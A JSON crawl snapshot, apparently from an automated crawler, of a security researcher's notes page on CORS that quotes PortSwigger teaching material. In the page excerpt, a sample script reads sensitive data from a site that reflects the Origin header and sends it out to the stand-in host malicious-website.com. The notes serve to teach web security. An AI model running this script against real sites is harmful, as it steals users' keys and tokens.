@@ -1,0 +1,233 @@
+{
+  "timestamp": "2026-04-04T06:55:56.468Z",
+  "step": 8,
+  "url": "https://www.sh1v4ng.in/notes/portswigger-cors",
+  "title": "Welcome | sh1v4ng",
+  "headings": [
+    "Cors",
+    "#Cross-origin resource sharing (CORS)",
+    "##What is CORS (cross-origin resource sharing)?",
+    "##Same-origin policy",
+    "###Relaxation of the same-origin policy",
+    "##Vulnerabilities arising from CORS configuration issues",
+    "###Server-generated ACAO header from client-specified Origin header",
+    "###Errors parsing Origin headers"
+  ],
+  "forms": [
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > form:nth-of-type(1)",
+      "method": "get",
+      "action": "https://www.sh1v4ng.in/notes/portswigger-cors",
+      "fields": [
+        {
+          "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > form:nth-of-type(1) > input:nth-of-type(1)",
+          "type": "text",
+          "placeholder": "Search..."
+        }
+      ]
+    }
+  ],
+  "textExcerpt": "> sh1v4ng _ About Skills Writeups Blogs Notes CV Contact Notes / Cors Cors 2024-01-01 #Cross-origin resource sharing (CORS) This learning path provides an in-depth understanding of CORS, including common examples of CORS-based attacks and how to protect against these attacks. ## What is CORS (cross-origin resource sharing)? Cross-origin resource sharing (CORS) is a browser mechanism which enables controlled access to resources located outside of a given domain. It extends and adds flexibility to the same-origin policy (SOP). However, it also provides potential for cross-domain attacks, if a website's CORS policy is poorly configured and implemented. CORS is not a protection against cross-origin attacks such as cross-site request forgery (CSRF). ## Same-origin policy The same-origin policy is a restrictive cross-origin specification that limits the ability for a website to interact with resources outside of the source domain. ### Relaxation of the same-origin policy The same-origin policy is very restrictive and consequently various approaches have been devised to circumvent the constraints. Many websites interact with subdomains or third-party sites in a way that requires full cross-origin access. A controlled relaxation of the same-origin policy is possible using cross-origin resource sharing (CORS). The cross-origin resource sharing protocol uses a suite of HTTP headers that define trusted web origins and associated properties such as whether authenticated access is permitted. These are combined in a header exchange between a browser and the cross-origin web site that it is trying to access. ## Vulnerabilities arising from CORS configuration issues Many modern websites use CORS to allow access from subdomains and trusted third parties. Their implementation of CORS may contain mistakes or be overly lenient to ensure that everything works, and this can result in exploitable vulnerabilities. ### Server-generated ACAO header from client-specified Origin header Some applications need to provide access to a number of other domains. Maintaining a list of allowed domains requires ongoing effort, and any mistakes risk breaking functionality. So some applications take the easy route of effectively allowing access from any other domain. One way to do this is by reading the Origin header from requests and including a response header stating that the requesting origin is allowed. For example, consider an application that receives the following request: JS GET /sensitive-victim-data HTTP/1.1 Host: vulnerable-website.com Origin: https://malicious-website.com Cookie: sessionid=... It then responds with: JS HTTP/1.1 200 OK Access-Control-Allow-Origin: https://malicious-website.com Access-Control-Allow-Credentials: true ... These headers state that access is allowed from the requesting domain (malicious-website.com) and that the cross-origin requests can include cookies (Access-Control-Allow-Credentials: true) and so will be processed in-session. Because the application reflects arbitrary origins in the Access-Control-Allow-Origin header, this means that absolutely any domain can access resources from the vulnerable domain. If the response contains any sensitive information such as an API key or CSRF token, you could retrieve this by placing the following script on your website: JS var req = new XMLHttpRequest(); req.onload = reqListener; req.open('get','https://vulnerable-website.com/sensitive-victim-data',true); req.withCredentials = true; req.send(); function reqListener() { location='//malicious-website.com/log?key='+this.responseText; }; ### Errors parsing Origin headers ← Back to notes > sh1v4ng _ _ GitHub LinkedIn shivangtiwari2415@gmail.com $ echo \"Open to Red Team Security Research and Security Engineering roles.\" > Open to Red Team Security Research and Security Engineering roles. $ uptime > Portfolio online since 2024 | Last updated: Mar 2026 \"No one is useless in this world who lightens the burdens of another.\" — Charles Dickens Considered a small donation if you found any of the walkthrough or blog posts helpful. Much appreciate :) Buy me a coffee © 2026 Shivang Tiwari. Built with Next.js. Hack the planet.",
+  "sameOriginLinks": [
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(1)",
+      "tagName": "a",
+      "role": "",
+      "text": "> sh1v4ng _",
+      "href": "https://www.sh1v4ng.in/"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(1)",
+      "tagName": "a",
+      "role": "",
+      "text": "About",
+      "href": "https://www.sh1v4ng.in/#about"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(2)",
+      "tagName": "a",
+      "role": "",
+      "text": "Skills",
+      "href": "https://www.sh1v4ng.in/#skills"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(3)",
+      "tagName": "a",
+      "role": "",
+      "text": "Writeups",
+      "href": "https://www.sh1v4ng.in/writeups"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(4)",
+      "tagName": "a",
+      "role": "",
+      "text": "Blogs",
+      "href": "https://www.sh1v4ng.in/blogs"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(5)",
+      "tagName": "a",
+      "role": "",
+      "text": "Notes",
+      "href": "https://www.sh1v4ng.in/notes"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(6)",
+      "tagName": "a",
+      "role": "",
+      "text": "CV",
+      "href": "https://www.sh1v4ng.in/cv"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > article:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > a:nth-of-type(1)",
+      "tagName": "a",
+      "role": "",
+      "text": "Notes",
+      "href": "https://www.sh1v4ng.in/notes"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > article:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(3) > a:nth-of-type(1)",
+      "tagName": "a",
+      "role": "",
+      "text": "← Back to notes",
+      "href": "https://www.sh1v4ng.in/notes"
+    },
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > footer:nth-of-type(1) > div:nth-of-type(3) > div:nth-of-type(1) > a:nth-of-type(1)",
+      "tagName": "a",
+      "role": "",
+      "text": "> sh1v4ng _ _",
+      "href": "https://www.sh1v4ng.in/"
+    }
+  ],
+  "buttons": [
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > button:nth-of-type(1)",
+      "tagName": "button",
+      "role": "",
+      "text": ""
+    }
+  ],
+  "inputs": [
+    {
+      "selector": "html > body:nth-of-type(1) > div:nth-of-type(2) > main:nth-of-type(1) > nav:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > div:nth-of-type(1) > form:nth-of-type(1) > input:nth-of-type(1)",
+      "tagName": "input",
+      "role": "",
+      "text": "",
+      "type": "text",
+      "placeholder": "Search..."
+    }
+  ],
+  "recentRequests": [
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/notes?_rsc=1oobr"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/notes?_rsc=1mtqb"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/cv?_rsc=1tz67"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/cv?_rsc=1t5fn"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/cv?_rsc=vwxkr"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/blogs?_rsc=1tz67"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/blogs?_rsc=kwg8e"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/blogs?_rsc=1hktj"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/writeups?_rsc=1tz67"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/writeups?_rsc=1w7by"
+    },
+    {
+      "method": "GET",
+      "resourceType": "script",
+      "status": 200,
+      "url": "https://www.sh1v4ng.in/_next/static/chunks/480-f40cf0f90fc0247e.js"
+    },
+    {
+      "method": "GET",
+      "resourceType": "script",
+      "status": 200,
+      "url": "https://www.sh1v4ng.in/_next/static/chunks/app/cv/page-436dd88bd1fbf6c7.js"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/writeups?_rsc=r325q"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/?_rsc=1tz67"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/?_rsc=r3gjn"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/search?_rsc=1tz67"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/search?_rsc=176oq"
+    },
+    {
+      "method": "GET",
+      "resourceType": "fetch",
+      "url": "https://www.sh1v4ng.in/search?_rsc=43qg7"
+    },
+    {
+      "method": "GET",
+      "resourceType": "script",
+      "status": 200,
+      "url": "https://www.sh1v4ng.in/_next/static/chunks/app/page-983629204f9c544d.js"
+    },
+    {
+      "method": "GET",
+      "resourceType": "script",
+      "status": 200,
+      "url": "https://www.sh1v4ng.in/_next/static/chunks/app/search/page-fc1e098f308b845b.js"
+    }
+  ],
+  "spaSignals": [
+    "nextjs",
+    "bundled-js",
+    "history-navigation"
+  ],
+  "screenshotPath": "/Users/sh1v4ng/crawlAI/runs/2026-04-04T06-52-24-515Z-www-sh1v4ng-in/screenshots/step-008.png"
+}
